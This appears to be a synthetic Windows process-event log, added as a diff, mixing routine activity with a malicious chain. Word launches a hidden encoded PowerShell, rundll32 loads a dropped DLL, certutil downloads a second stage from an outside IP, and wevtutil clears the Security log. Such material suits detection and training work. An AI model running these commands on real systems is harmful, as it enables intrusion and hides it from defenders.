@@ -1,0 +1,28 @@
+2026-12-30T03:00:01Z host=WIN-SRV-14 user=j.patel pid=1816 parent=explorer.exe proc=EXCEL.EXE signer=Microsoft status=OK project=erp-core
+2026-12-30T03:00:39Z host=WIN-SRV-14 user=j.patel pid=1852 parent=code.exe proc=git.exe signer=GitForWindows status=OK project=erp-core
+2026-12-30T03:01:16Z host=WIN-SRV-14 user=j.patel pid=1880 parent=services.exe proc=TiWorker.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:01:51Z host=WIN-SRV-14 user=j.patel pid=1913 parent=explorer.exe proc=OneDrive.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:02:28Z host=WIN-SRV-14 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:03:05Z host=WIN-SRV-14 user=j.patel pid=1958 parent=services.exe proc=svchost.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:03:40Z host=WIN-SRV-14 user=j.patel pid=1995 parent=explorer.exe proc=OUTLOOK.EXE signer=Microsoft status=OK project=erp-core
+2026-12-30T03:04:14Z host=WIN-SRV-14 user=j.patel pid=2041 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:04:49Z host=WIN-SRV-14 user=j.patel pid=2067 parent=explorer.exe proc=OneDrive.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:05:27Z host=WIN-SRV-14 user=j.patel pid=2097 parent=code.exe proc=node.exe signer=OpenJS status=OK project=erp-core
+2026-12-30T03:06:02Z host=WIN-SRV-14 user=j.patel pid=2111 parent=services.exe proc=svchost.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:06:36Z host=WIN-SRV-14 parent=helpdesk_script.ps1 proc=whoami.exe signer=Microsoft args="/user"
+2026-12-30T03:07:16Z host=WIN-SRV-14 user=j.patel pid=2183 parent=code.exe proc=git.exe signer=GitForWindows status=OK project=erp-core
+2026-12-30T03:07:49Z host=WIN-SRV-14 user=j.patel pid=2224 parent=services.exe proc=TiWorker.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:08:24Z host=WIN-SRV-14 user=j.patel pid=2249 parent=code.exe proc=node.exe signer=OpenJS status=OK project=erp-core
+2026-12-30T03:09:02Z host=WIN-SRV-14 user=j.patel pid=2277 parent=services.exe proc=TiWorker.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:09:36Z host=WIN-SRV-14 parent=winword.exe proc=powershell.exe args="-nop -w hidden -enc <redacted_blob>"
+2026-12-30T03:10:12Z host=WIN-SRV-14 parent=powershell.exe proc=rundll32.exe args="C:\ProgramData\helper.dll,Start"
+2026-12-30T03:10:53Z host=WIN-SRV-14 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:11:24Z host=WIN-SRV-14 parent=cmd.exe proc=certutil.exe args="-urlcache -split -f http://91.214.124.94/stage2.bin"
+2026-12-30T03:12:01Z host=WIN-SRV-14 user=j.patel pid=2436 parent=explorer.exe proc=OUTLOOK.EXE signer=Microsoft status=OK project=erp-core
+2026-12-30T03:12:36Z host=WIN-SRV-14 parent=cmd.exe proc=wevtutil.exe args="wevtutil cl Security"
+2026-12-30T03:13:17Z host=WIN-SRV-14 user=j.patel pid=2494 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:13:49Z host=WIN-SRV-14 user=j.patel pid=2529 parent=services.exe proc=SearchIndexer.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:14:28Z host=WIN-SRV-14 user=j.patel pid=2552 parent=explorer.exe proc=OneDrive.exe signer=Microsoft status=OK project=erp-core
+2026-12-30T03:15:03Z host=WIN-SRV-14 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:15:40Z host=WIN-SRV-14 user=j.patel pid=2622 parent=explorer.exe proc=EXCEL.EXE signer=Microsoft status=OK project=erp-core
+2026-12-30T03:16:17Z host=WIN-SRV-14 user=j.patel pid=2653 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=erp-core
